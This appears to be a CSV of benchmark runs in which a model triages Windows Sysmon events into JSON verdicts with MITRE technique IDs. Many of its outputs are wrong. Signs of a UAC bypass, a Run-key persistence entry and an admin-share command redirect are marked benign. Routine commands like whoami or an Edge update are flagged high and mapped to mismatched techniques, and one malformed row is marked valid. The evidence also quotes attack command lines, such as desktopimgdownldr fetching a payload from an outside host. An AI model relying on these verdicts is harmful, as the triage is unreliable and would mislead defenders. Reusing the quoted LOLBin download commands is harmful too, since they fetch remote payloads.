@@ -1,0 +1,652 @@
+run,id,valid,text,ttft_s,tokens_per_s,memory_mb
+1,CS-0006,True,"{
+    ""evidence"": [
+        ""EventID=13: System event, triggered by Rundll32.exe"",
+        ""ProcessId=24243: svchost.exe process"",
+        ""TargetObject: HKU\\S-1-5-21-1000000001-1000000002-1000000003-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SUpdate""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",81.44960250001168,6.789419609884571,2067.9
+1,CS-0010,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event"",
+        ""Process: rundll32.exe"",
+        ""CommandLine: rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",12.694996699981857,6.851980917327242,2067.9
+1,CS-0012,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event triggered by 'whoami /priv' command"",
+        ""user: CORP\\asmith"",
+        ""command line: 'whoami /priv'""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",12.073766999994405,6.811325889711253,2067.9
+1,CS-0013,True,"{
+    ""evidence"": [
+        ""EventID=13: Registry Key Modification"",
+        ""TargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-1000000001-1000000002-1000000003-1001\\windows.immersivecontrolpanel_cw5n1h2txyewy"",
+        ""Binary Data: rundll32.exe""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",8.96385169995483,6.867270026449633,2067.9
+1,CS-0018,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\System32\\rundll32.exe"",
+        ""command line: \""C:\\Windows\\System32\\rundll32.exe\"" zipfldr.dll,RouteTheCall c:\\Windows\\System32\\calc.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",13.194973799982108,6.696489652972413,2067.9
+1,CS-0019,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event"",
+        ""user: NT AUTHORITY\\SYSTEM"",
+        ""command line: echo msdhch > \\\\.\\pipe\\msdhch""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",11.882462700014003,6.783893110531623,2067.9
+1,CS-0036,True,"{
+    ""evidence"": [
+        ""EventID=7: WMI (Windows Management Instrumentation) event"",
+        ""Image: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"",
+        ""OriginalFileName: wmiutils.dll""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1027"",
+    ""recommended_action"": ""create_ticket""
+}",9.00682459998643,6.765345728858008,2067.9
+1,CS-0040,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: nltest /domain_trusts"",
+        ""command line: nltest /domain_trusts""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1036.003"",
+    ""recommended_action"": ""create_ticket""
+}",11.66320030001225,6.884072015433528,2067.9
+1,CS-0060,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\System32\\inetsrv\\appcmd.exe"",
+        ""command line: \""C:\\Windows\\System32\\inetsrv\\appcmd.exe\"" list apppool \""ERROR\""""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",19.606382599973585,6.711330718931342,2067.9
+1,CS-0073,True,"{
+  ""evidence"": [
+    ""EventID=12: CreateKey event"",
+    ""Image: C:\\Windows\\Explorer.EXE"",
+    ""TargetObject: HKU\\S-1-5-21-1000000001-1000000002-1000000003-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU""
+  ],
+  ""verdict"": ""benign"",
+  ""severity"": ""low"",
+  ""mitre_technique"": ""NONE"",
+  ""recommended_action"": ""no_action""
+}",8.462227299984079,6.936802448241189,2067.9
+1,CS-0076,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event triggered by 'whoami /groups'"",
+    ""user: CORP\\asmith"",
+    ""CommandLine: whoami /groups""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.001"",
+  ""recommended_action"": ""create_ticket""
+}",12.015702799952123,1.3676183784712497,2067.9
+1,CS-0079,True,"{
+    ""evidence"": [
+        ""EventID=13: Registry Key Modification"",
+        ""TargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-1000000001-1000000002-1000000003-1001\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe"",
+        ""ProcessId=16791: HxCalendarAppImm.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.001"",
+    ""recommended_action"": ""create_ticket""
+}",12.12031140003819,6.89589342288866,2067.9
+1,CS-0086,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: Util.exe"",
+        ""command line: Util.exe 30""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.002"",
+    ""recommended_action"": ""create_ticket""
+}",11.332680099993013,6.923989653287693,2067.9
+1,CS-0093,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""user: CORP\\asmith"",
+    ""command line: whoami /priv""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.001"",
+  ""recommended_action"": ""create_ticket""
+}",11.772277499956544,6.98431436689887,2067.9
+1,CS-0095,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: vshadow.exe"",
+        ""command line: vshadow.exe -nw -exec=c:\\windows\\System32\\notepad.exe c:\\""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",11.132925899990369,6.936962544949279,2067.9
+1,CS-0105,True,"{
+    ""evidence"": [
+        ""EventID=13: Registry Key Modification"",
+        ""TargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-1000000001-1000000002-1000000003-1001\\Microsoft.WindowsCamera_8wekyb3d8bbwe"",
+        ""Binary Data: C:\\Windows\\System32\\RuntimeBroker.exe""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",8.647640899987891,7.020124371166106,2067.9
+1,CS-0110,True,"{
+    ""evidence"": [
+        ""New thread ID: 1384"",
+        ""Source process: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"",
+        ""Target process: C:\\Program Files\\KeePass Password Safe 2\\KeePass.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.001"",
+    ""recommended_action"": ""create_ticket""
+}",10.842926100012846,6.92151155073252,2067.9
+1,CS-0112,True,"{
+    ""evidence"": [
+        ""EventID=7: Image (DLL) loaded"",
+        ""process: C:\\Program Files\\WindowsApps\\Microsoft.WindowsCalculator_10.1906.55.0_x64__8wekyb3d8bbwe\\Calculator.exe"",
+        ""loaded module: C:\\Windows\\System32\\urlmon.dll""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",10.305228099983651,7.018102683895091,2067.9
+1,CS-0114,True,"{
+    ""evidence"": [
+        ""EventID=7: Image (DLL) loaded"",
+        ""process: C:\\Windows\\System32\\sihost.exe"",
+        ""loaded module: C:\\Windows\\System32\\urlmon.dll""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1574.001"",
+    ""recommended_action"": ""create_ticket""
+}",8.820701999997254,6.8962588744784314,2067.9
+1,CS-0121,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event"",
+        ""user: CORP\\asmith"",
+        ""command line: whoami /priv""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",12.409599200007506,6.977486426048124,2067.9
+1,CS-0128,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: Util.exe"",
+        ""command line: Util.exe 23""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",11.517791300022509,6.940253898951642,2067.9
+1,CS-0131,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event for command execution"",
+        ""Command line: cmd.exe"",
+        ""User: CORP\\lfischer""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",11.689690299972426,6.6524309741477765,2067.9
+1,CS-0133,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event for process creation"",
+        ""process: C:\\Users\\pmartin\\Downloads\\Flash_update.exe"",
+        ""command line: \""C:\\Users\\pmartin\\Downloads\\Flash_update.exe\""""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",10.676873299991712,7.01041950053297,2067.9
+1,CS-0134,True,"{
+  ""evidence"": [
+    ""EventID=13: Registry value set"",
+    ""TargetObject: HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe\\ReportingMode"",
+    ""ProcessId: 17330""
+  ],
+  ""verdict"": ""benign"",
+  ""severity"": ""low"",
+  ""mitre_technique"": ""NONE"",
+  ""recommended_action"": ""no_action""
+}",7.833346700004768,7.035017342093588,2067.9
+1,CS-0136,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: rundll32.exe uxtheme.dll,#64"",
+        ""command line: rundll32.exe uxtheme.dll,#64""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",12.650400899990927,6.982485461655893,2067.9
+1,CS-0147,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: ipconfig /all"",
+        ""command line: ipconfig /all""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",11.609794699994382,6.989317590522142,2067.9
+1,CS-0148,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""process: Util.exe"",
+    ""command line: Util.exe 32""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.002"",
+  ""recommended_action"": ""create_ticket""
+}",11.44851389998803,7.028420942900134,2067.9
+1,CS-0152,True,"{
+    ""evidence"": [
+        ""EventID=11: Startup process detected"",
+        ""ProcessId=8049: System process"",
+        ""TargetFilename=C:\\Users\\jdoe\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\onedrive.exe""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",6.88878720003413,7.115839059581359,2067.9
+1,CS-0153,True,"{
+    ""evidence"": [
+        ""EventID=11: Process Monitor event"",
+        ""Process: C:\\Windows\\explorer.exe"",
+        ""Target filename: C:\\Users\\jdoe\\AppData\\Local\\Temp\\OskSupport.dll""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",6.685691000020597,7.110803681295747,2067.9
+1,CS-0155,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\System32\\rundll32.exe"",
+        ""command line: \""C:\\Windows\\System32\\rundll32.exe\"" advpack.dll,RegisterOCX c:\\Windows\\System32\\calc.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",12.938059800013434,6.939724840826463,2067.9
+1,CS-0171,True,"{
+    ""evidence"": [
+        ""user: NT AUTHORITY\\SYSTEM"",
+        ""CommandLine: whoami"",
+        ""ProcessId: 21076""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",11.50014530000044,6.983227775405034,2067.9
+1,CS-0183,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\System32\\rundll32.exe"",
+        ""command line: c:\\users\\tnguyen\\appdata\\local\\temp\\shdocvw.url""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",13.346909300016705,6.920955882413665,2067.9
+1,CS-0184,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event, process creation"",
+        ""process: cmd.exe"",
+        ""command line: /Q /c cd 1> \\\\127.0.0.1\\C$\\WqEVwJZYOe 2>&1""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",12.857364299998153,5.592980807025812,2067.9
+1,CS-0210,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\system32\\dism.exe"",
+        ""command line: /online /norestart /apply-unattend:\""C:\\Users\\mlopez\\AppData\\Local\\Temp\\oemsetup.xml\""""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1003.002"",
+    ""recommended_action"": ""create_ticket""
+}",13.580883299990091,5.337172889467504,2067.9
+1,CS-0225,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: whoami.exe"",
+        ""command line: whoami /groups""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",16.5980961000314,5.029822988150355,2067.9
+1,CS-0228,True,"{
+    ""evidence"": [
+        ""EventID=13: Registry Key Value Change"",
+        ""TargetObject: HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\notepad.exe"",
+        ""Value: GlobalFlag""
+    ],
+    ""verdict"": ""false_positive"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",9.186932800046634,5.298141648641583,2067.9
+1,CS-0234,True,"{
+    ""evidence"": [
+        ""EventID=13: Registry Key Modification"",
+        ""TargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-1000000001-1000000002-1000000003-1001\\Microsoft.WindowsCalculator_8wekyb3d8bbwe"",
+        ""Binary Data: Microsoft.WindowsCalculator_8wekyb3d8bbwe""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",11.807701999961864,5.448089303623613,2067.9
+1,CS-0246,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""CommandLine: nc.exe 127.0.0.1 1337"",
+    ""CurrentDirectory: c:\\Users\\Public\\Tools\\""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.002"",
+  ""recommended_action"": ""create_ticket""
+}",11.354928499960806,5.844103419096146,2067.9
+1,CS-0247,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: rundll32.exe uxtheme.dll,#64"",
+        ""command line: runcmdll32.exe uxtheme.dll,#64""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",13.983583399967756,5.430217299009346,2067.9
+1,CS-0253,True,"{
+  ""evidence"": [
+    ""EventID=13: Registry Key Modification"",
+    ""TargetObject: HKU\\S-1-5-21-1000000001-1000000002-1000000003-1001_Classes\\ms-settings\\shell\\open\\command\\DelegateExecute"",
+    ""ProcessId=26197: explorer.exe""
+  ],
+  ""verdict"": ""benign"",
+  ""severity"": ""low"",
+  ""mitre_technique"": ""NONE"",
+  ""recommended_action"": ""no_action""
+}",9.708475999999791,5.028457617476104,2067.9
+1,CS-0267,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\System32\\rundll32.exe"",
+        ""command line: c:\\Windows\\system32\\calc.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",16.16195240005618,5.475283413277741,2067.9
+1,CS-0281,True,"{
+    ""evidence"": [""Registry key modified: HKU\\S-1-5-21-1000000001-1000000002-1000000003-1001_CLASSES\\CLSID\\{84DA0A92-25E0-11D3-B9F7-00C04F4C8F5D}\\TreatAs\\{Default}\"", ""], ""verdict"": ""false_positive"", ""severity"": ""low"", ""mitre_technique"": ""NONE"", ""recommended_action"": ""no_action""}",13.347287200042047,6.014172598207891,2067.9
+1,CS-0293,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""user: CORP\\asmith"",
+    ""command line: whoami /groups""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.001"",
+  ""recommended_action"": ""create_ticket""
+}",13.190412700001616,5.463663164803408,2067.9
+1,CS-0297,True,"{
+    ""evidence"": [
+        ""EventID=11: Sysmon event indicating a file download and execution"",
+        ""Image: C:\\Program Files (x86)\\Microsoft\\EdgeUpdate\\Install\\{C56A7F1B-56C9-44A0-A308-E611E98E0EBB}\\MicrosoftEdge_X64_157.0.4341.46.exe"",
+        ""TargetFilename: C:\\Program Files (x86)\\Microsoft\\EdgeUpdate\\Install\\{C56A7F1B-56C9-44A0-A308-E611E98E0EBB}\\EDGEMITMP_3B1DE.tmp\\setup.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1003.006"",
+    ""recommended_action"": ""create_ticket""
+}",11.0866313999868,5.849684113890816,2067.9
+1,CS-0303,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: cmd /c desktopimgdownldr.exe"",
+        ""command line: cmd /c desktopimgdownldr.exe /lockscreenurl:https://a.uguu.se/Hv0bgvgHGNeH_Bin.7z /eventName:desktopimgdownldr""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",14.79223170003388,5.764590708285958,2067.9
+1,CS-0309,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""process: msxsl.exe"",
+    ""command line: msxsl.exe c:\\Users\\rbrown\\AppData\\Roaming\\Adobe\\test.dat""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1036.003"",
+  ""recommended_action"": ""create_ticket""
+}",14.02857349999249,6.19158287087878,2067.9
+1,CS-0310,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\system32\\svchost.exe"",
+        ""command line: C:\\Windows\\system32\\svchost.exe -k localService -p -s RemoteRegistry""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",12.758680300030392,5.844607690325275,2067.9
+1,CS-0313,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: sc stop CDPSvc"",
+        ""command line: sc stop CDPSvc""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.001"",
+    ""recommended_action"": ""create_ticket""
+}",13.712210699974094,6.044354893490838,2067.9
+1,CS-0314,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event"",
+        ""CommandLine: nltest /domain_trusts"",
+        ""ParentCommandLine: C:\\Windows\\system32\\cmd.exe /c \""nltest /domain_trusts\""""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1078.001"",
+    ""recommended_action"": ""create_ticket""
+}",13.060136499989312,5.8252422659896315,2067.9
+1,CS-0316,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event"",
+        ""CommandLine: systeminfo"",
+        ""CurrentDirectory: c:\\ProgramData\\""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1003"",
+    ""recommended_action"": ""create_ticket""
+}",11.560488100047223,5.818724504186258,2067.9
+1,CS-0325,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: whoami.exe"",
+        ""command line: whoami /all""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",12.948439300002065,5.133245800086015,2067.9
+1,CS-0331,True,"{
+  ""evidence"": [
+    ""EventID=13: Registry Key Modification"",
+    ""TargetObject: HKLM\\SOFTWARE\\Wow6432Node\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging\\EnableScriptBlockLogging"",
+    ""ProcessId: 29472""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1053.001"",
+  ""recommended_action"": ""create_ticket""
+}",9.306346700002905,5.7924884530890655,2067.9
+1,CS-0338,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event for process creation"",
+        ""Process: C:\\Windows\\System32\\cmd.exe"",
+        ""Command Line: /c del /q \""C:\\Users\\pmartin\\Downloads\\Flash_update.exe\""""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",14.048643299960531,5.479172236213101,2067.9
+1,CS-0348,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: C:\\Windows\\system32\\wbem\\wmiprvse.exe"",
+        ""command line: C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1027.002"",
+    ""recommended_action"": ""create_ticket""
+}",13.093804500007536,5.6314532471412875,2067.9
+1,CS-0353,True,"{
+  ""evidence"": [
+    ""EventID=1: Sysmon event"",
+    ""user: CORP\\asmith"",
+    ""command line: whoami /groups""
+  ],
+  ""verdict"": ""true_positive"",
+  ""severity"": ""high"",
+  ""mitre_technique"": ""T1059.001"",
+  ""recommended_action"": ""create_ticket""
+}",14.085894499963615,5.418683222789595,2067.9
+1,CS-0371,True,"{
+    ""evidence"": [
+        ""EventID=12: CreateKey event"",
+        ""Image: C:\\Windows\\Explorer.EXE"",
+        ""TargetObject: HKU\\S-1-5-21-1000000001-1000000002-1000000003-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU""
+    ],
+    ""verdict"": ""benign"",
+    ""severity"": ""low"",
+    ""mitre_technique"": ""NONE"",
+    ""recommended_action"": ""no_action""
+}",9.438869699952193,5.949272326982897,2067.9
+1,CS-0375,True,"{
+    ""evidence"": [
+        ""EventID=1: Sysmon event for process creation"",
+        ""Process: cmd.exe"",
+        ""Command Line: cmd.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1059.001"",
+    ""recommended_action"": ""create_ticket""
+}",12.609392100013793,5.657271043968991,2067.9
+1,CS-0382,True,"{
+    ""evidence"": [
+        ""Sysmon event 13: registry key modification"",
+        ""target registry key: HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"",
+        ""target value name: taskhost.exe""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.001"",
+    ""recommended_action"": ""create_ticket""
+}",8.042108400026336,5.660027142946046,2067.9
+1,CS-0394,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: whoami.exe"",
+        ""command line: whoami /priv""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1053.002"",
+    ""recommended_action"": ""create_ticket""
+}",14.466191600018647,5.871847515174714,2067.9
+1,CS-0397,True,"{
+    ""evidence"": [
+        ""Sysmon event 1: process creation"",
+        ""process: desktopimgdownldr.exe"",
+        ""command line: /lockscreenurl:https://a.uguu.se/Hv0bgvgHGNeH_Bin.7z /eventName:desktopimgdownldr""
+    ],
+    ""verdict"": ""true_positive"",
+    ""severity"": ""high"",
+    ""mitre_technique"": ""T1021.002"",
+    ""recommended_action"": ""create_ticket""
+}",15.80230969999684,5.607200716003704,2067.9
